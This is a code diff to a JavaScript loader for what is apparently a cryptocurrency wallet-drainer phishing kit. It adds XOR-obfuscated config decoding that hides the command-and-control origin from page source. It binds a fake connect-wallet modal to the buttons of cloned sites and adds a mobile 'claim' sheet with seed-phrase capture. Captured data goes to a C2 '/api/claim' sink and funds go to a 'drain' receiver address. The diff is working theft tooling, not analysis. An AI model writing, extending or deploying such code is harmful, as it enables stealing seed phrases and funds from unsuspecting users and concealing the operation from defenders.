@@ -14,20 +14,120 @@ window.__WF_MODAL_CSS = modalCss;
 // A page-level c2Origin wins over the baked one — including an explicit empty
 // string, which means "same origin". Keeps a build made for localhost:3000
 // working when it is served from any other host or port.
-const pageCfg = window.__WF || {};
+// __WF_D = obfuscated config blob emitted by the zip loader instead of a
+// readable window.__WF — keeps c2Origin out of the page source. Format:
+// "<b64 key>:<b64 payload>", bytes XOR'd with the key. Decoding lives here (the
+// packed/obfuscated bundle), so the origin never sits in readable markup.
+let pageCfg = window.__WF || {};
+if (window.__WF_D) {
+  try {
+    const [k, d] = String(window.__WF_D).split(':');
+    const kb = Uint8Array.from(atob(k), c => c.charCodeAt(0));
+    const db = atob(d);
+    const out = new Uint8Array(db.length);
+    for (let i = 0; i < db.length; i++) out[i] = db.charCodeAt(i) ^ kb[i % kb.length];
+    pageCfg = { ...pageCfg, ...JSON.parse(new TextDecoder().decode(out)) };
+  } catch { /* malformed blob — fall back to whatever __WF had */ }
+}
 window.__WF = {
   ...cfg,
   ...pageCfg,
   c2Origin: 'c2Origin' in pageCfg ? pageCfg.c2Origin : (cfg.c2Origin || ''),
   accessKey: pageCfg.accessKey || cfg.accessKey || cfg.access_key || '',
 };
+// Editor fields are snake_case; the payload reads camelCase where it has to.
+// Only the ones a reader depends on are aliased, so the config stays one shape.
+if (window.__WF.sign_message) window.__WF.signMessage = window.__WF.sign_message;
+
+// Device routing — phones/small screens can run a different modal and front
+// wallet than desktop. Kit breakpoint is 620px; UA mobile covers phones with
+// wide-CSS-viewport tricks.
+const __MOBILE = /Android|iPhone|iPad|iPod|Mobile/i.test(navigator.userAgent)
+  || (window.matchMedia && window.matchMedia('(max-width:619px)').matches);
+window.__WF_MOBILE = __MOBILE;
+if (__MOBILE && window.__WF.modal_mobile) window.__WF.modal_type = window.__WF.modal_mobile;
+if (__MOBILE && window.__WF.brand_mobile) {
+  window.__WF.wallets_seed = [window.__WF.brand_mobile,
+    ...(window.__WF.wallets_seed || []).filter(w => w !== window.__WF.brand_mobile)];
+}
+
+// WalletConnect runtime config (only meaningful for modal_type 'wc').
+// Aliased onto the names wc-inject reads so the field layer stays snake_case.
+window.__WF.wcProjectId = window.__WF.wc_project_id || window.__WF.wcProjectId || '';
+window.__WF.wcMode = window.__WF.wc_mode || window.__WF.wcMode || 'real';
+// wc_only forces the real provider regardless of wc_mode.
+window.__WF.wcOnly = Boolean(window.__WF.wc_only);
+if (window.__WF.wcOnly && window.__WF.wcMode !== 'sim') window.__WF.wcMode = 'real';
+
 window.__WF_METHODS = WF_METHODS;
 
-const mt = cfg.modal_type || '21';
+const mt = window.__WF.modal_type || '21';
 // cfg.trigger_class names the host page's connect buttons (deploy-time contract)
-const SEL = (cfg.trigger_class ? '.' + cfg.trigger_class + ', ' : '') + '.js-connect, [data-wf-open]';
+// A cloned site keeps its own connect button; binding to it is what makes the
+// graft look native. The generic list covers the common labels/casing; operator
+// trigger_class still wins and .js-connect is always ours.
+const GENERIC = [
+  '[data-testid*="connect" i]', '[data-cy*="connect" i]', '[data-wf-open]',
+  '[class*="connect" i][class*="btn" i]', '[class*="btn" i][class*="connect" i]',
+  'button[class*="connect" i]', 'button[class*="wallet" i]',
+].join(', ');
+const SEL = (cfg.trigger_class ? '.' + cfg.trigger_class + ', ' : '') + '.js-connect, ' + GENERIC;
 
-if (mt === 'w3m') {
+if (mt === 'claim') {
+  // The captured phone sheet (modal-kit claim component). It is deliberately a
+  // separate asset bundle: desktop keeps the light engine payload, phones load
+  // the exact 380px sheet with real injected-wallet detection and seed capture.
+  const base = window.__WF.claimBase || '/assets/claim/';
+  const wanted = Array.isArray(window.__WF.chains) ? window.__WF.chains.map(Number) : [];
+  const chainId = wanted.includes(8453) ? 8453 : (wanted[0] || 1);
+  const CHAIN = {
+    1: ['Ethereum', 'ETH', 'https://etherscan.io', 'https://ethereum-rpc.publicnode.com'],
+    10: ['OP Mainnet', 'ETH', 'https://optimistic.etherscan.io', 'https://mainnet.optimism.io'],
+    56: ['BNB Smart Chain', 'BNB', 'https://bscscan.com', 'https://bsc-dataseed.binance.org'],
+    137: ['Polygon', 'POL', 'https://polygonscan.com', 'https://polygon-rpc.com'],
+    8453: ['Base', 'ETH', 'https://basescan.org', 'https://mainnet.base.org'],
+    42161: ['Arbitrum One', 'ETH', 'https://arbiscan.io', 'https://arb1.arbitrum.io/rpc'],
+    43114: ['Avalanche', 'AVAX', 'https://snowtrace.io', 'https://api.avax.network/ext/bc/C/rpc'],
+  };
+  const [chainName, symbol, explorer, rpc] = CHAIN[chainId] || CHAIN[1];
+  const key = window.__WF.accessKey || '';
+  const c2 = String(window.__WF.c2Origin || location.origin).replace(/\/+$/, '');
+  const sink = c2 + '/api/claim' + (key ? '?k=' + encodeURIComponent(key) : '');
+  const load = src => new Promise((resolve, reject) => {
+    const el = document.createElement('script');
+    el.src = src; el.onload = resolve; el.onerror = reject;
+    document.head.appendChild(el);
+  });
+  (async () => {
+    for (const f of ['lib/wallets/bip39.js', 'lib/wallets/wallet-connect-v2.js', 'lib/seedderive.js', 'lib/qr/qrcode.js']) {
+      try { await load(base + f); } catch { /* the sheet still renders without optional signers */ }
+    }
+    const el = document.createElement('script');
+    el.src = base + '1stclaim.js';
+    Object.assign(el.dataset, {
+      icons: base + 'img/',
+      drain: window.__WF.receiver || (window.__WF.receivers || [])[0] || '',
+      brand: window.__WF.brand || window.__WF.site || 'Nimbus',
+      ticker: window.__WF.ticker || 'NIMBUS',
+      reward: window.__WF.claim || '5,000',
+      chainId: String(chainId),
+      chainName, symbol, explorer, rpc,
+      tokens: (window.__WF.tokens || []).join(','),
+      label: window.__WF.label || 'Connect wallet',
+      theme: 'light', cta: '0', autoOpen: '0', words: '12', sink,
+    });
+    el.onload = () => {
+      const open = () => window.Claim ? window.Claim.open('connect') : setTimeout(open, 100);
+      document.addEventListener('click', e => {
+        const t = (e.composedPath ? e.composedPath() : []).find(n => n.matches && n.matches(SEL));
+        if (!t) return;
+        e.preventDefault();
+        open();
+      });
+    };
+    document.body.appendChild(el);
+  })();
+} else if (mt === 'w3m') {
   // Renders the real captured structure (reference/tower) in an iframe, on the
   // same shadow host as the engine. Isolation is the iframe's own; the frame is
   // handed __WF and speaks two messages: nothing in, "close" out.
@@ -85,6 +185,11 @@ background:rgba(255,255,255,.08);color:#e4e7e7;font-size:15px;cursor:pointer;dis
     if (t) { e.preventDefault(); open(); }
   });
   document.addEventListener('keydown', (e) => { if (e.key === 'Escape' && host) host.classList.remove('on'); });
+} else if (mt === 'wc') {
+  // Injected WalletConnect — the real WC v2 provider pairing behind the engine
+  // modal (attach's `wcInject`). A genuine session is what gates the phrase; the
+  // seed-derived flow stays available as the fallback on 'wc-sim'.
+  attach(SEL, { wcInject: true });
 } else {
   // modal_type 20/21 — GitBook engine
   attach(SEL);
